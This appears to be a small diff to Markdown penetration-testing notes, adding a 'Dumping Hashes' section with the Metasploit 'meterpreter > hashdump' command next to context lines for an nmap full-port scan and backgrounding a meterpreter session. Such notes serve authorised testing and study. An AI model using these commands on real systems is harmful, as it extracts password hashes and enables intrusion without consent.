@@ -13,3 +13,7 @@ db_nmap -sV -p- -T5 <IP>
 meterpreter > bg
 ```
 
+#### Dumping Hashes
+```
+meterpreter > hashdump
+```
